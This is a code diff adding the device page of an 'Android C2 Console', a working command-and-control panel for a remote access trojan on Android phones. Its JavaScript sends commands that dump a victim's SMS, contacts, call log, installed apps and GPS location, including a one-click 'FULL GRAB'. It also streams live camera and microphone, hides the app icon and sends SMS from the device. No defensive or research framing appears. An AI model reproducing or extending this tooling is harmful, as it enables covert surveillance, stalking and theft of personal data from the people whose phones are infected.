@@ -1,0 +1,348 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>Android C2 - Device</title>
+<link rel="stylesheet" href="/static/style.css">
+</head>
+<body>
+<header>
+    <h1>Android<span>C2</span> Console</h1>
+    <nav>
+        <a href="/">Dashboard</a>
+        <a href="/payload">Payload Generator</a>
+    </nav>
+</header>
+<main>
+    <div class="grid-2">
+        <div>
+            <div class="panel">
+                <h3>Device Info <span class="badge offline" id="statusBadge">...</span></h3>
+                <div class="kv" id="devInfo">Loading...</div>
+            </div>
+            <div class="panel">
+                <h3>Granted Permissions <span class="small muted" id="permCount"></span></h3>
+                <div class="perm-grid" id="permList">Loading...</div>
+            </div>
+        </div>
+        <div>
+            <div class="panel">
+                <h3>Command Panel</h3>
+                <div class="commands" id="cmdGrid"></div>
+                <button class="btn danger mt" id="btnGrab">FULL GRAB - SMS + Contacts + CallLog + Location + Apps</button>
+            </div>
+        </div>
+    </div>
+
+    <!-- LIVE STREAMING PANEL -->
+    <div class="panel" id="livePanel">
+        <h3>LIVE MONITORING <span class="badge offline" id="liveStatus">STOPPED</span></h3>
+        <div class="grid-2">
+
+            <div class="stream-box">
+                <div class="stream-title">📷 Live Camera</div>
+                <div class="stream-body">
+                    <img id="camFrame" src="" alt="Camera stream" style="display:none;width:100%;border-radius:8px;background:#000;">
+                    <div class="empty" id="camEmpty">Camera off hai. START karein.</div>
+                    <div class="row-btns">
+                        <button class="btn primary small" id="btnCamStart">▶ START CAMERA</button>
+                        <button class="btn danger small" id="btnCamStop">■ STOP CAMERA</button>
+                    </div>
+                    <div class="small muted" id="camInfo"></div>
+                </div>
+            </div>
+
+            <div class="stream-box">
+                <div class="stream-title">🎙 Live Voice (Microphone)</div>
+                <div class="stream-body">
+                    <audio id="voicePlayer" controls style="width:100%;display:none"></audio>
+                    <div class="empty" id="voiceEmpty">Microphone off hai. START karein.</div>
+                    <div class="row-btns">
+                        <button class="btn primary small" id="btnVoiceStart">▶ START MIC</button>
+                        <button class="btn danger small" id="btnVoiceStop">■ STOP MIC</button>
+                    </div>
+                    <div class="small muted" id="voiceInfo"></div>
+                </div>
+            </div>
+
+            <div class="stream-box">
+                <div class="stream-title">📍 Live Location</div>
+                <div class="stream-body">
+                    <div class="kv" id="locInfo" style="grid-template-columns:110px 1fr">No location yet.</div>
+                    <div class="row-btns">
+                        <button class="btn primary small" id="btnLocStart">▶ START GPS</button>
+                        <button class="btn danger small" id="btnLocStop">■ STOP GPS</button>
+                    </div>
+                    <a class="btn small mt" id="locMapLink" href="#" target="_blank" style="display:none">Google Maps par kholo ↗</a>
+                </div>
+            </div>
+
+            <div class="stream-box">
+                <div class="stream-title">⚡ Snapshot / Actions</div>
+                <div class="stream-body">
+                    <div class="row-btns">
+                        <button class="btn small" id="btnPhoto">📸 Take Photo</button>
+                        <button class="btn small" id="btnHideApp">🙈 Hide App Icon</button>
+                        <button class="btn small" id="btnShowApp">👁 Show App Icon</button>
+                    </div>
+                    <div class="small muted mt">SMS Send:</div>
+                    <div class="row-2">
+                        <input type="text" id="smsTo" placeholder="Number e.g. 03xxxxxxxxx">
+                        <input type="text" id="smsBody" placeholder="Message text">
+                    </div>
+                    <button class="btn small mt" id="btnSmsSend">✉ Send SMS</button>
+                    <div class="small muted mt" id="actionInfo"></div>
+                </div>
+            </div>
+
+        </div>
+    </div>
+
+    <div class="panel">
+        <h3>Task History &amp; Results</h3>
+        <div class="tasks" id="taskList"><div class="empty">Loading...</div></div>
+    </div>
+</main>
+<script src="/static/app.js"></script>
+<script>
+const AID = "{{ aid }}";
+
+const COMMANDS = [
+    { type: "device_info", name: "Device Info", desc: "Model, Android ID, serial, phone number, uptime" },
+    { type: "battery", name: "Battery", desc: "Level, charging state, temperature, voltage" },
+    { type: "network_info", name: "Network Info", desc: "WiFi SSID, IP address, carrier" },
+    { type: "sms_dump", name: "SMS Dump", desc: "Inbox SMS", params: [{ k: "limit", v: "50" }] },
+    { type: "contacts", name: "Contacts", desc: "Contact list (name + number)", params: [{ k: "limit", v: "500" }] },
+    { type: "call_log", name: "Call Log", desc: "Call history", params: [{ k: "limit", v: "100" }] },
+    { type: "location", name: "Location", desc: "GPS fix (lat/lon/accuracy)", params: [{ k: "timeout_ms", v: "15000" }] },
+    { type: "camera_photo", name: "Take Photo", desc: "Camera se photo (app foreground hona chahiye)" },
+    { type: "apps", name: "Installed Apps", desc: "Saare installed packages ki list" },
+    { type: "open_url", name: "Open URL", desc: "Browser mein URL kholo", params: [{ k: "url", v: "https://example.com" }] },
+    { type: "toast", name: "Toast Message", desc: "Screen par notification dikhao", params: [{ k: "message", v: "Hello from C2!" }] },
+    { type: "vibrate", name: "Vibrate", desc: "Phone vibrate karo", params: [{ k: "ms", v: "1500" }] },
+    { type: "screen_on", name: "Screen On", desc: "Screen jaga kar rakhna", params: [{ k: "seconds", v: "30" }] },
+];
+
+function cmdCard(c) {
+    return `<div class="cmd">
+        <div class="name">${esc(c.name)} <button class="btn small primary" data-cmd="${esc(c.type)}">Run</button></div>
+        <div class="desc">${esc(c.desc)}</div>
+        ${(c.params || []).map(p => `<div class="params"><label>${esc(p.k)}</label>
+            <input type="text" data-param="${esc(p.k)}" value="${esc(p.v)}"></div>`).join("")}
+    </div>`;
+}
+
+async function refresh() {
+    try {
+        const d = await api("/api/device/" + AID);
+        const a = d.agent;
+        const badge = document.getElementById("statusBadge");
+        badge.textContent = a.online ? "ONLINE" : "OFFLINE";
+        badge.className = "badge " + (a.online ? "online" : "offline");
+        document.getElementById("devInfo").innerHTML = [
+            ["Model", a.model], ["Manufacturer", a.manufacturer], ["Android Version", a.android_version],
+            ["SDK Level", a.sdk], ["Android ID", a.android_id], ["App Version", a.app_version],
+            ["Carrier", a.carrier], ["Network", a.network_type], ["Battery", a.battery >= 0 ? a.battery + "%" : "-"],
+            ["IP (server view)", a.ip], ["First Seen", fmtTime(a.first_seen)], ["Last Seen", fmtTime(a.last_seen)],
+            ["Poll Interval", a.interval + "s"]
+        ].map(([k, v]) => `<div class="k">${esc(k)}</div><div>${esc(v || "-")}</div>`).join("");
+
+        const perms = a.permissions || [];
+        document.getElementById("permCount").textContent = "(" + perms.length + " granted)";
+        const pl = document.getElementById("permList");
+        pl.innerHTML = perms.length
+            ? perms.map(p => `<span class="perm granted">${esc(permName(p))}</span>`).join("")
+            : '<span class="muted">Koi permission grant nahi hui. App khol kar "Grant All Permissions" dabayein.</span>';
+
+        const tasks = await api("/api/device/" + AID + "/tasks");
+        const tl = document.getElementById("taskList");
+        if (!tasks.tasks.length) {
+            tl.innerHTML = '<div class="empty">Abhi koi task nahi. Command panel se task bhejein.</div>';
+            return;
+        }
+        tl.innerHTML = tasks.tasks.map(t => `
+            <div class="task">
+                <div class="top">
+                    <span class="type">${esc(t.type)}</span>
+                    <span class="badge ${esc(t.status)}">${esc(t.status.toUpperCase())}</span>
+                    <span class="time">${fmtTime(t.completed_at || t.created_at)}</span>
+                    <button class="btn small" onclick="copyText(JSON.stringify(${JSON.stringify(t.result || {})}))">Copy</button>
+                </div>
+                ${t.status !== "pending" ? `<pre>${esc(prettyJson(t.result))}</pre>` : '<div class="small muted">pending...</div>'}
+            </div>`).join("");
+    } catch (e) {
+        document.getElementById("devInfo").innerHTML = '<div class="empty">Error: ' + esc(e.message) + '</div>';
+    }
+}
+
+async function sendCmd(type, params) {
+    try {
+        const r = await api("/api/device/" + AID + "/command", {
+            method: "POST",
+            body: JSON.stringify({ type, params })
+        });
+        showToast("Task sent (" + (r.count || 1) + ")");
+        setTimeout(refresh, 1500);
+    } catch (e) { showToast("Error: " + e.message); }
+}
+
+// ---------- LIVE CAMERA ----------
+let camTimer = null;
+function camStart() {
+    sendCmd("live_cam_start", {});
+    setCamUI(true);
+}
+function camStop() {
+    sendCmd("live_cam_stop", {});
+    setCamUI(false);
+}
+function setCamUI(on) {
+    const img = document.getElementById("camFrame");
+    const empty = document.getElementById("camEmpty");
+    const info = document.getElementById("camInfo");
+    clearInterval(camTimer);
+    if (on) {
+        empty.style.display = "none";
+        img.style.display = "block";
+        img.src = "/api/stream/" + AID + "/frame.jpg?t=" + Date.now();
+        camTimer = setInterval(() => {
+            img.src = "/api/stream/" + AID + "/frame.jpg?t=" + Date.now();
+        }, 400);
+        info.textContent = "Live stream chal raha hai (~6 fps).";
+        document.getElementById("btnCamStart").textContent = "CAMERA ON";
+    } else {
+        empty.style.display = "block";
+        img.style.display = "none";
+        img.src = "";
+        info.textContent = "Camera stream stopped.";
+        document.getElementById("btnCamStart").textContent = "▶ START CAMERA";
+    }
+}
+
+// ---------- LIVE VOICE ----------
+let voiceTimer = null;
+let voiceSeq = 0;
+function voiceStart() {
+    sendCmd("live_voice_start", { chunk_ms: 3000 });
+    setVoiceUI(true);
+}
+function voiceStop() {
+    sendCmd("live_voice_stop", {});
+    setVoiceUI(false);
+}
+function setVoiceUI(on) {
+    clearInterval(voiceTimer);
+    const player = document.getElementById("voicePlayer");
+    const empty = document.getElementById("voiceEmpty");
+    const info = document.getElementById("voiceInfo");
+    if (on) {
+        empty.style.display = "none";
+        player.style.display = "block";
+        voiceSeq = 0;
+        pollVoiceChunks();
+        voiceTimer = setInterval(pollVoiceChunks, 4000);
+        info.textContent = "Voice chunks receive ho rahe hain. Audio player se sun sakte hain.";
+        document.getElementById("btnVoiceStart").textContent = "MIC ON";
+    } else {
+        empty.style.display = "block";
+        player.style.display = "none";
+        player.pause();
+        info.textContent = "Microphone stream stopped.";
+        document.getElementById("btnVoiceStart").textContent = "▶ START MIC";
+    }
+}
+async function pollVoiceChunks() {
+    try {
+        const r = await api("/api/stream/" + AID + "/audio/list");
+        const player = document.getElementById("voicePlayer");
+        if (r.chunks && r.chunks.length && player) {
+            const newest = r.chunks[r.chunks.length - 1];
+            if (newest >= voiceSeq) {
+                voiceSeq = newest;
+                const url = "/api/stream/" + AID + "/audio/chunk/" + newest;
+                if (player.src.split("?")[0] !== url) {
+                    player.src = url;
+                    player.play().catch(() => {});
+                }
+            }
+        }
+    } catch (e) { /* ignore */ }
+}
+
+// ---------- LIVE LOCATION ----------
+let locTimer = null;
+function locStart() {
+    sendCmd("live_loc_start", { interval_sec: 15 });
+    setLocUI(true);
+}
+function locStop() {
+    sendCmd("live_loc_stop", {});
+    setLocUI(false);
+}
+function setLocUI(on) {
+    clearInterval(locTimer);
+    if (on) {
+        pollLocation();
+        locTimer = setInterval(pollLocation, 8000);
+        document.getElementById("btnLocStart").textContent = "GPS ON";
+    } else {
+        document.getElementById("btnLocStart").textContent = "▶ START GPS";
+    }
+}
+async function pollLocation() {
+    try {
+        const r = await api("/api/device/" + AID + "/location");
+        const loc = r.location;
+        const box = document.getElementById("locInfo");
+        if (!loc) {
+            box.innerHTML = '<div class="k">Status</div><div>waiting...</div>';
+            return;
+        }
+        const acc = loc.accuracy ? Math.round(loc.accuracy) + "m" : "?";
+        box.innerHTML = [
+            ["Lat", loc.lat], ["Lon", loc.lon], ["Accuracy", acc],
+            ["Altitude", loc.altitude != null ? loc.altitude + "m" : "?"], ["Time", fmtTime(loc.time)]
+        ].map(([k, v]) => `<div class="k">${esc(k)}</div><div>${esc(String(v))}</div>`).join("");
+        const link = document.getElementById("locMapLink");
+        link.href = "https://www.google.com/maps?q=" + loc.lat + "," + loc.lon;
+        link.style.display = "inline-block";
+    } catch (e) { /* ignore */ }
+}
+
+// ---------- actions ----------
+document.getElementById("btnPhoto").addEventListener("click", () => sendCmd("camera_photo", {}));
+document.getElementById("btnHideApp").addEventListener("click", () => sendCmd("hide_app", {}));
+document.getElementById("btnShowApp").addEventListener("click", () => sendCmd("show_app", {}));
+document.getElementById("btnSmsSend").addEventListener("click", () => {
+    const to = document.getElementById("smsTo").value.trim();
+    const body = document.getElementById("smsBody").value.trim();
+    if (!to || !body) { showToast("Number aur message dono bharo"); return; }
+    sendCmd("sms_send", { to, body });
+    document.getElementById("actionInfo").textContent = "SMS bhejne ka task bheja gaya: " + to;
+});
+
+// ---------- wire up ----------
+document.getElementById("btnCamStart").addEventListener("click", camStart);
+document.getElementById("btnCamStop").addEventListener("click", camStop);
+document.getElementById("btnVoiceStart").addEventListener("click", voiceStart);
+document.getElementById("btnVoiceStop").addEventListener("click", voiceStop);
+document.getElementById("btnLocStart").addEventListener("click", locStart);
+document.getElementById("btnLocStop").addEventListener("click", locStop);
+
+document.getElementById("cmdGrid").innerHTML = COMMANDS.map(cmdCard).join("");
+document.getElementById("cmdGrid").addEventListener("click", e => {
+    const btn = e.target.closest("button[data-cmd]");
+    if (!btn) return;
+    const card = btn.closest(".cmd");
+    const params = {};
+    card.querySelectorAll("input[data-param]").forEach(inp => { params[inp.dataset.param] = inp.value; });
+    sendCmd(btn.dataset.cmd, params);
+});
+document.getElementById("btnGrab").addEventListener("click", () => sendCmd("grab_all", {}));
+
+refresh();
+setInterval(refresh, 5000);
+</script>
+</body>
+</html>
